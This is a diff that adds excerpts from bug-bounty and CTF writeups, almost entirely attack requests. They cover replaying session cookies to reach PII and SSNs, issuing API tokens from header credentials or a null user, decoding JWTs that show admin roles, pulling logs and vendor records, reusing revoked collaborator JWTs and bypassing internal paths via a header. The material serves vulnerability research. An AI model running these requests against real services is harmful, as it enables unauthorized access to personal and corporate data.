@@ -820,3 +820,198 @@ Sec-Fetch-Dest: empty
 Sec-Fetch-Mode: corsSec-Fetch-Site: same-site
 Te: trailers
 ```
+
+## 48. Exposing PII and SSNs through Persistent Session Tokens — $15,000 Bug Bounty
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /apply/information/test.step.php HTTP/2
+Host: example.com
+Cookie: redactedSession=50e3ab903b3a050035d1b2d74c4bbd711278
+```
+
+## 49. No Credentials? No Problem. We Trust You.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -s "https://[REDACTED]-wfapi.[REDACTED].com/swagger/v2/swagger.json" \
+  -o /dev/null \
+  -w "HTTP: %{http_code}  Size: %{size_download} bytes\n"
+```
+
+## 50. No Credentials? No Problem. We Trust You.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -s "https://[REDACTED]-wfapi.[REDACTED].com/swagger/v2/swagger.json" | \
+  python3 -c "
+import json, sys
+d = json.load(sys.stdin)
+op = d['paths']['/api/v2/User/Token']['post']
+for p in op['parameters']:
+    print(f'Param: {p[\"name\"]} → location={p[\"in\"]} required={p.get(\"required\",False)}')
+print(f'Total endpoints: {len(d[\"paths\"])}')
+"
+```
+
+## 51. No Credentials? No Problem. We Trust You.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+Param: UserName  → location=header  required=False
+Param: Password  → location=header  required=False
+Param: payloadId → location=header  required=False
+Total endpoints: 501
+```
+
+## 52. No Credentials? No Problem. We Trust You.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -s -X POST "https://[REDACTED]-wfapi.[REDACTED].com/api/v2/User/Token" \
+  -H "UserName: [REDACTED-TESTUSER]" \
+  -H "Password: [REDACTED-TESTPASS]" \
+  -H "Content-Type: application/json" \
+  | python3 -m json.tool
+```
+
+## 53. No Credentials? No Problem. We Trust You.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -s -X POST "https://[REDACTED]-wfapi.[REDACTED].com/api/v2/User/Token" \
+  -H "UserName: [REDACTED-TESTUSER]" \
+  -H "Password: [REDACTED-TESTPASS]" \
+  -H "Content-Type: application/json" | python3 -c "
+import json, sys, base64
+data = json.load(sys.stdin)
+jwt = data['accessToken']
+payload = jwt.split('.')[1]
+payload += '=' * (4 - len(payload) % 4)
+claims = json.loads(base64.b64decode(payload))
+user = json.loads(claims['User'])
+print(json.dumps({
+    'UserName': user['UserName'],
+    'UserId':   user['UserId'],
+    'Roles':    user['Roles'],
+    'Issuer':   claims['iss'],
+    'Expires':  claims['exp']
+}, indent=2))
+"
+```
+
+## 54. No Credentials? No Problem. We Trust You.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+{
+  "UserName": "[REDACTED-TESTUSER]",
+  "UserId":   "[REDACTED-ID]",
+  "Roles":    ["requestmanageradmin"],
+  "Issuer":   "https://[REDACTED].com",
+  "Expires":  1774782420
+}
+```
+
+## 55. No Credentials? No Problem. We Trust You.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+NULL_TOKEN=$(curl -s -X POST "https://[REDACTED]-wfapi.[REDACTED].com/api/v2/User/Token" \
+  -H "UserName: [REDACTED-NULLUSER]" \
+  -H "Password: [REDACTED-TESTPASS]" \
+  -H "Content-Type: application/json" \
+  | python3 -c "import json,sys; print(json.load(sys.stdin)['accessToken'])")
+```
+
+## 56. No Credentials? No Problem. We Trust You.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -s "https://[REDACTED]-wfapi.[REDACTED].com/api/v2/application/processList" \
+  -H "accessToken: $NULL_TOKEN" \
+  -H "Accept: application/json" | python3 -m json.tool
+```
+
+## 57. No Credentials? No Problem. We Trust You.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+[
+  {"Name": "Request_Manager",                "DisplayName": "Request Manager"},
+  {"Name": "Vendor_Onboarding",              "DisplayName": "Vendor Onboarding"},
+  {"Name": "Vendor_Manager_Assignment_table","DisplayName": "Vendor Manager Assignment Master"},
+  {"Name": "Announcement",                   "DisplayName": "Manage Announcement"}
+]
+```
+
+## 58. No Credentials? No Problem. We Trust You.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+TOKEN=$(curl -s -X POST "https://[REDACTED]-wfapi.[REDACTED].com/api/v2/User/Token" \
+  -H "UserName: [REDACTED-TESTUSER]" \
+  -H "Password: [REDACTED-TESTPASS]" \
+  -H "Content-Type: application/json" \
+  | python3 -c "import json,sys; print(json.load(sys.stdin)['accessToken'])")
+curl -s -X POST "https://[REDACTED]-wfapi.[REDACTED].com/api/v2/application/GetWFAPILogs" \
+  -H "accesstoken: $TOKEN" \
+  -H "Content-Type: application/json" \
+  -H "Accept: application/json" \
+  -d '{}' \
+  -w "\nHTTP: %{http_code}  Size: %{size_download} bytes\n" \
+  -o logs_response.json
+```
+
+## 59. No Credentials? No Problem. We Trust You.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -s -X POST \
+  "https://[REDACTED]-wfapi.[REDACTED].com/api/v2/application/GetBmRecords?processName=Vendor_Onboarding" \
+  -H "accessToken: $TOKEN" \
+  -H "Accept: application/json" \
+  -o raw_bm.json \
+  -w "HTTP: %{http_code}\n"
+```
+
+## 60. Access Revoked, But the Resources Were Still Accessible
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /api/widget/{widgetId}/get_widget
+Authorization: Bearer <COLLABORATOR_JWT>
+```
+
+## 61. Access Revoked, But the Resources Were Still Accessible
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /api/widget/{widgetId}/get_widget
+Authorization: Bearer <SAME_COLLABORATOR_JWT>
+```
+
+## 62. Access Revoked, But the Resources Were Still Accessible
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /api/models/glb/{modelId}
+Authorization: Bearer <SAME_VIEWER_JWT>
+```
+
+## 63. CTF Walkthrough
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /test/internal/internal/submissions
+Header: 
+Script_name: /internal
+```
+
+## 64. Cross-Instance JWT Trust
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+{"fields":["timestamp","rule_name","event_severity","request_uri","client_ip"],
+ "timerange":{"start":<now-86400>},"page":{"length":5}}
+```
